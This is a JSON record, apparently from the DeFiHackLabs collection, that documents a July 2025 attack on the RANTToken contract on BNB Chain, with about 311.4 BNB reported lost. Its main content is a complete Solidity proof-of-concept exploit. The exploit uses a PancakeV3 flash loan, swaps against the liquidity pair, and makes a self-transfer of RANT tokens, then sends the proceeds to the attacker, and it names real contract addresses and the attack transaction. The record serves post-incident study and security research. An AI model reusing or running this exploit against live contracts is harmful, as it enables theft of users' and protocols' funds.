@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20250701_ranttoken",
+  "slug": "ranttoken_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "RANTToken",
+  "attack_date": "2025-07-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0xc321ac21a07b3d593b269acdace69c3762ca2dd0#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : ~ 311.4 BNB\n// Attacker : https://bscscan.com/address/0xad2cb8f48e74065a0b884af9c5a4ecbba101be23\n// Attack Contract : https://bscscan.com/address/0x1e2d48e640243b04a9fa76eb49080e9ab110b4ac\n// Created Attack Contract: https://bscscan.com/address/0xFd9267eE6594bD8E82e8030c353870fA1773F7f8\n// Vulnerable Contract : https://bscscan.com/address/0xc321ac21a07b3d593b269acdace69c3762ca2dd0\n// Attack Tx : https://bscscan.com/tx/0x2d9c1a00cf3d2fda268d0d11794ad2956774b156355e16441d6edb9a448e5a99\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0xc321ac21a07b3d593b269acdace69c3762ca2dd0#code\n\n// @Analysis\n// Post-mortem : N/A\n// Twitter Guy : https://x.com/Phalcon_xyz/status/1941788315549946225\n// Twitter Guy : https://x.com/AgentLISA_ai/status/1942162643437203531\n// Hacking God : N/A\n\naddress constant RANT = 0xc321AC21A07B3d593B269AcdaCE69C3762CA2dd0;\naddress constant wBNB = 0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c;\naddress constant BSC_USD = 0x55d398326f99059fF775485246999027B3197955;\naddress constant PANCAKE_V3_POOL = 0x172fcD41E0913e95784454622d1c3724f546f849;\naddress constant PANCAKE_ROUTER = 0x10ED43C718714eb63d5aA57B78B54704E256024E;\naddress constant CAKE_LP = 0x42A93C3aF7Cb1BBc757dd2eC4977fd6D7916Ba1D;\naddress constant BNB_EVE = 0xD3b0d838cCCEAe7ebF1781D11D1bB741DB7Fe1A7;\n\ncontract RANTToken_exp is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 52_974_382 - 1;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        // Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        // fundingToken = BSC_USD;\n\n        vm.label(RANT, \"RANT\");\n        vm.label(wBNB, \"WBNB\");\n        vm.label(BSC_USD, \"BSC-USD\");\n        vm.label(PANCAKE_V3_POOL, \"PancakeV3Pool\");\n        vm.label(PANCAKE_ROUTER, \"PancakeSwap: Router v2\");\n        vm.label(CAKE_LP, \"0x42a9_Cake-LP\");\n        vm.label(BNB_EVE, \"Validator : BNBEve\");\n    }\n\n    function testExploit() public balanceLog {\n        AttackContract attackContract = new AttackContract();\n        attackContract.start();\n    }\n\n    receive() external payable {\n        // Handle the received funds\n    }\n}\n\ncontract AttackContract {\n    address attacker;\n    uint256 borrowAmount = 2_813_769_505_544_453_342_436;\n\n    constructor() {\n        attacker = msg.sender;\n    }\n\n    function start() public {\n        IPancakeV3PoolActions(PANCAKE_V3_POOL).flash(\n            address(this), 0, borrowAmount, hex\"00000000000000000000000000000000000000000000009888e5694d8ba9c4e4\"\n        );\n    }\n\n    function pancakeV3FlashCallback(uint256 fee0, uint256 fee1, bytes calldata data) external {\n        IWBNB(payable(wBNB)).approve(PANCAKE_ROUTER, type(uint256).max);\n        IPancakePair(CAKE_LP).swap(\n            0,\n            96_605_739_642_631_517_916_080_650,\n            address(this),\n            hex\"00000000000000000000000000000000000000000000009888e5694d8ba9c4e4\"\n        );\n\n        IERC20(RANT).transfer(RANT, 10_733_970_071_403_501_990_675_973);\n\n        // console.log(\"Received funds in AttackContract: %s\", address(this).balance);\n        IWBNB(payable(wBNB)).deposit{value: address(this).balance}();\n\n        IWBNB(payable(wBNB)).transfer(PANCAKE_V3_POOL, borrowAmount + fee1);\n\n        uint256 withdraw = IWBNB(payable(wBNB)).balanceOf(address(this));\n        // console.log(\"Withdrawn from wBNB: %s\", withdraw);\n        IWBNB(payable(wBNB)).withdraw(withdraw);\n        // console.log(\"Withdrawn from wBNB: %s\", address(this).balance);\n\n        //???\n        (bool success,) = payable(BNB_EVE).call{value: 0.1 ether}(\"\"); // Send all BNB to the validator\n\n        (bool success2,) = payable(attacker).call{value: address(this).balance}(\"\"); // Send all BNB to the attacker\n    }\n\n    function pancakeCall(address _sender, uint256 _amount0, uint256 _amount1, bytes calldata _data) external {\n        IWBNB(payable(wBNB)).transfer(CAKE_LP, borrowAmount);\n    }\n\n    receive() external payable {\n        // Handle the received funds\n        // console.log(\"Received funds in AttackContract: %s\", msg.value);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-07/RANTToken_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/AgentLISA_ai/status/1942162643437203531",
+      "https://x.com/Phalcon_xyz/status/1941788315549946225"
+    ]
+  }
+}
